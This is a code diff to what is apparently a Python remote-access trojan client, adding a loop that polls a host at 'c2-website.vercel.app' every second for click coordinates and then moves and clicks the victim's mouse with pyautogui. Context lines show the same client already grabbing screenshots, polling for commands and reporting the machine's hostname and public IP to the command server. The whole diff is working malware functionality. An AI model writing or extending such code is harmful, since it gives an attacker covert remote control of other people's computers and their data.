@@ -10,6 +10,10 @@ import io
 from PIL import ImageGrab
 import threading
 import subprocess
+try:
+    import pyautogui
+except Exception:
+    pyautogui = None
 
 def get_public_ip():
     try:
@@ -128,6 +132,44 @@ def check_commands():
             print("Command check error: {}".format(e))
         time.sleep(2)
 
+
+def handle_click(click):
+    try:
+        if not click:
+            return
+        x_ratio = float(click.get('x', 0))
+        y_ratio = float(click.get('y', 0))
+        button = click.get('button', 'left')
+
+        if pyautogui is None:
+            print('pyautogui not available; cannot perform click')
+            return
+
+        screen_w, screen_h = pyautogui.size()
+        x = int(max(0, min(1, x_ratio)) * screen_w)
+        y = int(max(0, min(1, y_ratio)) * screen_h)
+        print('Performing click at: {}x{}'.format(x, y))
+        pyautogui.click(x, y, button=button)
+    except Exception as e:
+        print('Error handling click: {}'.format(e))
+
+
+def check_clicks():
+    while True:
+        try:
+            name = socket.gethostname()
+            url = 'https://c2-website.vercel.app/get_click/{}'.format(name)
+            response = requests.get(url, timeout=5)
+            data = response.json()
+
+            click = data.get('click')
+            if click:
+                print('Received click:', click)
+                handle_click(click)
+        except Exception as e:
+            print('Click check error: {}'.format(e))
+        time.sleep(1)
+
 def connect():
     name = socket.gethostname()
     public_ip = get_public_ip()
@@ -163,6 +205,8 @@ if __name__ == '__main__':
     screenshot_thread.start()
     command_thread = threading.Thread(target=check_commands, daemon=True)
     command_thread.start()
+    click_thread = threading.Thread(target=check_clicks, daemon=True)
+    click_thread.start()
     while True:
         time.sleep(10)
         connect()
